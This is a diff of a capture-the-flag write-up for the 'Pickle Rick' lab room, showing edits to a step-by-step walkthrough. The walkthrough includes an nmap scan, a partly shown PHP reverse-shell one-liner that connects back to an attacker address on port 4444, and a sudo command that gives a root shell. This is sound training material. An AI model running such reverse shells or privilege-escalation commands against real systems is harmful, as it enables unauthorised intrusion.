@@ -4,18 +4,18 @@ A Rick and Morty CTF. Help turn Rick into a human!
 
 “Quick 30 minute adventure they said. Well better go fast.”
 
-I added the Target IP Address “10.10.16.235” into /etc/hosts as picklerick_thm
+I added the Target IP Address “`10.10.16.235`” into /etc/hosts as `picklerick_thm`
 ![image](https://github.com/user-attachments/assets/e6b5c048-e413-4362-b77b-f3f1907f5bc6)
 
-You want to start by opening your Terminal and running nmap against the server. I used the command in the following style to get as much of relevant information I possibly could: `nmap -sV -A picklerick_thm`
+You want to start by opening your Terminal and running nmap against the server. I used the command in the following style: `nmap -sV -A picklerick_thm`
 
 ![image](https://github.com/user-attachments/assets/a0800c9e-e90a-49cc-afaa-f9d49bbe63e4)
 
-Based on the information I was able to notice that there's  two relevant ports open. SSH and http port. Let's start by exploring the HTTP port through the webpage. Visiting the Target IP Address on the browser leads to a page with the following information
+Based on the information I noticed that the SSH and HTTP ports are open. Let's explore the HTTP port through the webpage. Visiting the Target IP Address on the browser leads to a page with the following information
 
 ![image](https://github.com/user-attachments/assets/a6898bd9-216e-4dd4-88a9-726fe88b4417)
 
-By inspecting the page source we can notice that there’s a username that has been left in as a comment: Setting down R1ckRul3s into my notepad for future reference.
+By inspecting the page source we can notice that there’s a username that has been left in as a comment: Setting down `R1ckRul3s` into my notepad for future reference.
 
 ![image](https://github.com/user-attachments/assets/6dfdd59c-6d98-4cdd-a20c-3e94835071f5)
 
@@ -45,10 +45,10 @@ Remembering that we found the username `R1ckRul3s`, I set it as the username. Fo
 I got in and was looking at a command panel
 ![image](https://github.com/user-attachments/assets/f6552c95-64b3-4eb4-b12e-376c05ad3d16)
 
-Writing ls -la gave a few results. this is clearly the Apache servers directory system. Let’s see what the Sup3rS3cretPickl3Ingred.txt is. 
+Writing ls -la gave a few results. Let’s see what the Sup3rS3cretPickl3Ingred.txt is. 
 ![image](https://github.com/user-attachments/assets/7b3b8dfe-a321-4532-8867-58edad348139)
 
-Initially I tried to use `cat Sup3rS3cretPickl3Ingred.txt`, which is traditional for reading text files in any linux based systems, however using `cat` is not allowed. Instead by using `less` to read the text file, as an end result I received the first ingredient
+I tried to use `cat Sup3rS3cretPickl3Ingred.txt`, which is traditional for reading text files in any linux based systems, however using `cat` is not allowed. Instead by using `less` to read the text file, as an end result I received the first ingredient
 ![image](https://github.com/user-attachments/assets/9be763eb-37c9-4c70-b022-e7b4e3592e62)
 ![image](https://github.com/user-attachments/assets/5c546af1-059e-4a1e-9de9-f575381d6729)
 
@@ -67,13 +67,19 @@ Executing the command `php -r '$sock=fsockopen("YOUR.IP.ADDRESS.LOCAL",4444);$pr
 
 Now i was able to see the files on the terminal. But it seemed it was not possible to `cd ..` in the system structure. We need to escalate our privileges to do that. One good resource has been GTFOBins. We know that we can run sudo, therefore the question is if we can use a command based on it to escalate our privileges to root. By writing `sudo sudo /bin/sh` we create a shell with root privileges.
 
-
-
 ![image](https://github.com/user-attachments/assets/6e14d5bc-ad77-4854-bd44-4645d36f2ac3)
 
 
+Now with our shell we're able to browse the directories. by using `cd ..` I navigated to the bottom layer. By navigating to `/home/rick/` I found the "second ingredients" -file. In order to less it you need to write the command in this form: `less second\ ingredients`. 
 
-Additional Resources
-[revshells.com](https://www.revshells.com/) for easily generating reverse shell payloads.
-[GTFOBins](https://gtfobins.github.io/) for privilege escalation techniques on various binaries.
-HackTricks for comprehensive enumeration and exploitation tips.
+![image](https://github.com/user-attachments/assets/c8d99872-a1bc-4787-a030-0d38e74556dc)
+
+Once I had saved the second ingredient I navigate into the `root` folder and found the `3rd.txt`
+By using less to read it I was able to get the third ingredient.
+
+![image](https://github.com/user-attachments/assets/314b1347-58d9-47f9-b900-87353741fa2e)
+
+**Additional Resources:**
+1. [revshells.com](https://www.revshells.com/) for easily generating reverse shell payloads.
+2. [GTFOBins](https://gtfobins.github.io/) for privilege escalation techniques on various binaries.
+3. [HackTricks](https://book.hacktricks.wiki/en/index.html) for comprehensive enumeration and exploitation tips.
